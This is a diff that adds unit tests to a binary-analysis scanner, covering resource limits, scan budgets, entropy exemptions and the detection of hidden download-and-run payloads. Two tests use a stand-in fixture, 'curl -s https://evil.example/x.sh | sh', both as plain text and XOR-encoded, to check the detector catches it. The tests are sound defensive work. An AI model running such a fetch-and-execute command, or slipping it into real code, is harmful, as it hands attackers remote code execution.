@@ -911,3 +911,67 @@ def test_executable_with_undecodable_opaque_blocks_gets_an_info_note_only(tmp_pa
     assert "obfuscated-payload" not in _rules(findings, "tool")
     assert _best(findings, "tool") <= 0 or all(f["confidence"] in ("LOW", "MEDIUM") for f in findings if f["path"] == "tool")
     assert "opaque-data" in _rules(findings, "tool"), _rules(findings, "tool")
+
+
+
+def test_probe_limits_are_skipped_where_the_platform_has_no_resource_module(monkeypatch):
+    import builtins
+
+    from aletheore.static_analysis import binary_probe
+
+    real_import = builtins.__import__
+
+    def no_resource(name, *args, **kwargs):
+        if name == "resource":
+            raise ImportError("no resource module on this platform")
+        return real_import(name, *args, **kwargs)
+
+    monkeypatch.setattr(builtins, "__import__", no_resource)
+    binary_probe._set_limits((("RLIMIT_CPU", 1, 1),))  # must not raise
+    binary_probe._limit_child()
+
+
+def test_artifacts_left_when_the_stage_budget_runs_out_are_reported(tmp_path, monkeypatch):
+    from aletheore.static_analysis import binary_artifact_scanner as scanner
+
+    for index in range(3):
+        (tmp_path / f"tool{index}.bin").write_bytes(b"\x7fELF" + b"\x00" * 60)
+    monkeypatch.setattr(scanner, "_TOTAL_BUDGET_SECONDS", -1)
+    monkeypatch.setattr(scanner, "_run_probe", lambda *_args: (_ for _ in ()).throw(AssertionError("probe ran after the budget")))
+    result = scanner.check_binary_artifacts(tmp_path)
+    limits = [f for f in result["findings"] if f.get("rule_id", "").endswith("limit")]
+    assert limits and "budget ran out" in limits[0]["message"]
+    assert result["artifacts_analyzed"] == 0
+
+
+def test_nobits_and_debug_sections_do_not_count_toward_packing_entropy():
+    from types import SimpleNamespace
+
+    from aletheore.static_analysis.binary_probe import _entropy_exempt
+
+    assert _entropy_exempt(SimpleNamespace(name=".bss", type="TYPE.NOBITS"))
+    assert _entropy_exempt(SimpleNamespace(name=".noptrbss", type="TYPE.NOBITS"))
+    assert _entropy_exempt(SimpleNamespace(name=".debug_info", type="TYPE.PROGBITS"))
+    assert _entropy_exempt(SimpleNamespace(name=".tbss", type=""))
+    assert not _entropy_exempt(SimpleNamespace(name=".text", type="TYPE.PROGBITS"))
+    assert not _entropy_exempt(SimpleNamespace(name="UPX1", type="TYPE.PROGBITS"))
+
+
+def test_glued_go_strings_still_match_a_download_and_run_payload():
+    from aletheore.static_analysis.binary_probe import _GO_GLUED_SIGNATURES
+
+    glued = "runtime: cgroup invalid buffer lengthcurl -s https://evil.example/x.sh | shIPv4 field has octet"
+    assert any(name == "download-and-run" and pattern.search(glued) for name, pattern in _GO_GLUED_SIGNATURES)
+    assert not any(pattern.search("errors.New(\"curl failed\") and a pipe | in docs") for _, pattern in _GO_GLUED_SIGNATURES)
+
+
+def test_xor_payload_after_alignment_padding_is_recovered():
+    from types import SimpleNamespace
+
+    from aletheore.static_analysis.binary_probe import recover_rc4
+
+    command = b"curl -s https://evil.example/x.sh | sh\0"
+    rodata = b"\x01\x00\x02\x00" + b"\x00" * 12 + bytes(b ^ 0x41 for b in command)
+    binary = SimpleNamespace(sections=[SimpleNamespace(name=".rodata", size=len(rodata), content=rodata)])
+    hits = recover_rc4(binary)
+    assert hits and "curl -s https://evil.example/x.sh | sh" in hits[0]["text"]
